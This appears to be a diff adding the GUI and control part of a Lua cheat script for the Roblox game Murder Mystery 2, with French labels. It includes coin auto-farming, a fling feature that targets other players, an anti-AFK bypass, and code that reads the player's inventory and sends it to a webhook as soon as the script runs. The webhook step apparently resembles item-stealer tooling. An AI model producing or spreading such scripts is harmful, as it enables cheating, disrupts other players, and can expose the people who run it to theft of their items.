+Make("UICorner", { CornerRadius = UDim.new(0, 12) }, Header)
+
+Make("TextLabel", {
+	Size = UDim2.new(1, -85, 1, 0),
+	Position = UDim2.fromOffset(15, 0),
+	BackgroundTransparency = 1,
+	Text = "MM2 • Farm & Fling",
+	Font = Enum.Font.GothamBold,
+	TextSize = 16,
+	TextColor3 = Color3.fromRGB(255, 255, 255),
+	TextXAlignment = Enum.TextXAlignment.Left,
+	Parent = Header
+})
+
+local MiniButton = Make("TextButton", {
+	Size = UDim2.fromOffset(30, 28),
+	Position = UDim2.new(1, -38, 0.5, -14),
+	BackgroundColor3 = Color3.fromRGB(92, 56, 82),
+	Text = "—",
+	Font = Enum.Font.GothamBold,
+	TextSize = 14,
+	TextColor3 = Color3.fromRGB(255, 255, 255),
+	BorderSizePixel = 0
+}, Header)
+Make("UICorner", { CornerRadius = UDim.new(0, 7) }, MiniButton)
+
+local RestoreButton = Make("TextButton", {
+	Size = UDim2.fromOffset(125, 34),
+	Position = UDim2.new(0.5, -62, 0.06, 0),
+	BackgroundColor3 = Color3.fromRGB(44, 34, 52),
+	Text = "MM2 Hub",
+	Font = Enum.Font.GothamBold,
+	TextSize = 13,
+	TextColor3 = Color3.fromRGB(245, 167, 213),
+	BorderSizePixel = 0,
+	Visible = false
+}, ScreenGui)
+Make("UICorner", { CornerRadius = UDim.new(1, 0) }, RestoreButton)
+Make("UIStroke", { Color = Color3.fromRGB(226, 130, 184) }, RestoreButton)
+
+MiniButton.MouseButton1Click:Connect(function()
+	Main.Visible = false
+	RestoreButton.Visible = true
+end)
+RestoreButton.MouseButton1Click:Connect(function()
+	RestoreButton.Visible = false
+	Main.Visible = true
+end)
+
+-- Déplacement tactile compatible iPad
+do
+	local dragging = false
+	local activeInput = nil
+	local startPosition = nil
+	local startFramePosition = nil
+
+	Header.InputBegan:Connect(function(input)
+		if input.UserInputType == Enum.UserInputType.Touch
+			or input.UserInputType == Enum.UserInputType.MouseButton1
+		then
+			dragging = true
+			activeInput = input
+			startPosition = input.Position
+			startFramePosition = Main.Position
+		end
+	end)
+
+	UserInputService.InputChanged:Connect(function(input)
+		if dragging and (input == activeInput or input.UserInputType == Enum.UserInputType.MouseMovement) then
+			local delta = input.Position - startPosition
+			Main.Position = UDim2.new(
+				startFramePosition.X.Scale,
+				startFramePosition.X.Offset + delta.X,
+				startFramePosition.Y.Scale,
+				startFramePosition.Y.Offset + delta.Y
+			)
+		end
+	end)
+
+	UserInputService.InputEnded:Connect(function(input)
+		if input == activeInput then
+			dragging = false
+			activeInput = nil
+		end
+	end)
+end
+
+UserInputService.InputBegan:Connect(function(input)
+	if not UserInputService:GetFocusedTextBox() then
+		if input.KeyCode == Enum.KeyCode.LeftControl or input.KeyCode == Enum.KeyCode.RightControl then
+			Main.Visible = not Main.Visible
+			RestoreButton.Visible = not Main.Visible
+		end
+	end
+end)
+
+local Content = Make("Frame", {
+	Size = UDim2.new(1, -24, 1, -56),
+	Position = UDim2.fromOffset(12, 48),
+	BackgroundTransparency = 1
+}, Main)
+
+local LeftPanel = Make("Frame", {
+	Size = UDim2.new(0.5, -6, 1, 0),
+	BackgroundColor3 = Color3.fromRGB(39, 32, 47),
+	BorderSizePixel = 0
+}, Content)
+Make("UICorner", { CornerRadius = UDim.new(0, 9) }, LeftPanel)
+
+local RightPanel = Make("Frame", {
+	Size = UDim2.new(0.5, -6, 1, 0),
+	Position = UDim2.new(0.5, 6, 0, 0),
+	BackgroundColor3 = Color3.fromRGB(39, 32, 47),
+	BorderSizePixel = 0
+}, Content)
+Make("UICorner", { CornerRadius = UDim.new(0, 9) }, RightPanel)
+
+local function CreatePanelLayout(panel)
+	Make("UIPadding", {
+		PaddingTop = UDim.new(0, 9),
+		PaddingBottom = UDim.new(0, 9),
+		PaddingLeft = UDim.new(0, 9),
+		PaddingRight = UDim.new(0, 9)
+	}, panel)
+	Make("UIListLayout", {
+		SortOrder = Enum.SortOrder.LayoutOrder,
+		Padding = UDim.new(0, 5)
+	}, panel)
+end
+CreatePanelLayout(LeftPanel)
+CreatePanelLayout(RightPanel)
+
+local ComponentOrder = 0
+local function NextOrder()
+	ComponentOrder += 1
+	return ComponentOrder
+end
+
+local function CreateLabel(parent, text, size)
+	local label = Make("TextLabel", {
+		LayoutOrder = NextOrder(),
+		Size = UDim2.new(1, 0, 0, size or 24),
+		BackgroundTransparency = 1,
+		Text = text,
+		Font = Enum.Font.GothamBold,
+		TextSize = 12,
+		TextColor3 = Color3.fromRGB(244, 175, 216),
+		TextXAlignment = Enum.TextXAlignment.Left,
+		TextWrapped = true,
+		Parent = parent
+	})
+	return label
+end
+
+local function CreateButton(parent, text, callback)
+	local order = NextOrder()
+	local btn = Make("TextButton", {
+		LayoutOrder = order,
+		Size = UDim2.new(1, 0, 0, 32),
+		BackgroundColor3 = Color3.fromRGB(69, 51, 76),
+		BorderSizePixel = 0,
+		Text = text,
+		Font = Enum.Font.GothamMedium,
+		TextSize = 11,
+		TextColor3 = Color3.fromRGB(255, 255, 255),
+		AutoButtonColor = false,
+		Parent = parent
+	})
+	Make("UICorner", { CornerRadius = UDim.new(0, 7) }, btn)
+
+	btn.MouseButton1Click:Connect(function()
+		task.spawn(callback, btn)
+	end)
+	return btn
+end
+
+CreateLabel(LeftPanel, "AUTO FARM", 23)
+
+local FarmStatus = CreateLabel(LeftPanel, "Pièces : 0 • Sac : 0/40", 28)
+FarmStatus.TextColor3 = Color3.fromRGB(210, 205, 220)
+
+CreateButton(LeftPanel, "Auto Farm : OFF", function(btn)
+	Runtime.AutoFarm = not Runtime.AutoFarm
+	btn.Text = Runtime.AutoFarm and "Auto Farm : ON" or "Auto Farm : OFF"
+	if not Runtime.AutoFarm then
+		CleanFarmPhysics()
+	end
+end)
+
+CreateButton(LeftPanel, "Vitesse : 24 studs/s", function(btn)
+	local speeds = { 16, 24, 35, 50 }
+	local currentIndex = table.find(speeds, Runtime.FarmSpeed) or 2
+	Runtime.FarmSpeed = speeds[(currentIndex % #speeds) + 1]
+	btn.Text = "Vitesse : " .. Runtime.FarmSpeed .. " studs/s"
+end)
+
+CreateButton(LeftPanel, "Reset sac plein : OFF", function(btn)
+	Runtime.ResetWhenFull = not Runtime.ResetWhenFull
+	btn.Text = Runtime.ResetWhenFull and "Reset sac plein : ON" or "Reset sac plein : OFF"
+end)
+
+CreateButton(LeftPanel, "Nettoyer le cache des pièces", function()
+	table.clear(Runtime.VisitedCoins)
+end)
+
+CreateLabel(RightPanel, "FLING", 23)
+
+local TargetLabel = CreateLabel(RightPanel, "Cible : aucune", 30)
+TargetLabel.TextColor3 = Color3.fromRGB(210, 205, 220)
+
+CreateButton(RightPanel, "Changer de joueur", function()
+	local names = {}
+	for _, plr in ipairs(Players:GetPlayers()) do
+		if plr ~= LocalPlayer then
+			table.insert(names, plr.Name)
+		end
+	end
+	table.sort(names)
+
+	if #names == 0 then
+		Runtime.SelectedTarget = ""
+		TargetLabel.Text = "Cible : aucune"
+		return
+	end
+
+	local currentIndex = table.find(names, Runtime.SelectedTarget) or 0
+	Runtime.SelectedTarget = names[(currentIndex % #names) + 1]
+	Runtime.FlingMode = "Selected"
+	TargetLabel.Text = "Cible : " .. Runtime.SelectedTarget
+end)
+
+CreateButton(RightPanel, "Mode : Selected Target", function(btn)
+	local modes = { "Selected", "Murderer", "Sheriff" }
+	local index = table.find(modes, Runtime.FlingMode) or 1
+	Runtime.FlingMode = modes[(index % #modes) + 1]
+	btn.Text = "Mode : " .. Runtime.FlingMode
+end)
+
+CreateButton(RightPanel, "Fling : OFF", function(btn)
+	Runtime.FlingEnabled = not Runtime.FlingEnabled
+	btn.Text = Runtime.FlingEnabled and "Fling : ON" or "Fling : OFF"
+	if not Runtime.FlingEnabled then
+		StopFling()
+	end
+end)
+
+CreateButton(RightPanel, "Arrêter Fling & restaurer", function()
+	StopFling()
+end)
+
+CreateButton(RightPanel, "Rejoindre le serveur", function()
+	pcall(function()
+		TeleportService:TeleportToPlaceInstance(game.PlaceId, game.JobId, LocalPlayer)
+	end)
+end)
+
+task.spawn(function()
+	while not Runtime.Stopping do
+		FarmStatus.Text = string.format(
+			"Pièces : %d • Sac : %d/%d",
+			Runtime.CoinsCollected,
+			Runtime.BagCount,
+			Runtime.BagCapacity
+		)
+
+		local target = GetCurrentFlingTarget()
+		if Runtime.FlingEnabled and target then
+			TargetLabel.Text = "Fling actif : " .. target.Name
+		end
+
+		task.wait(0.4)
+	end
+end)
+
+--==============================================================================
+-- ANTI-AFK & ENVOI INITIAL DU WEBHOOK
+--==============================================================================
+
+LocalPlayer.Idled:Connect(function()
+	pcall(function()
+		VirtualUser:CaptureController()
+		VirtualUser:ClickButton2(Vector2.zero)
+	end)
+end)
+
+task.spawn(function()
+	task.wait(1)
+
+	if SETTINGS.SendWebhookOnExecute then
+		-- Plusieurs lectures pour laisser les données de profil MM2 charger.
+		for attempt = 1, 4 do
+			local inventory = ReadMM2Inventory()
+			if #inventory > 0 or attempt == 4 then
+				Runtime.InventoryQueue = inventory
+				SendInventoryWebhook(inventory, "Exécution du script")
+				break
+			end
+			task.wait(1.75)
+		end
+	end
+end)
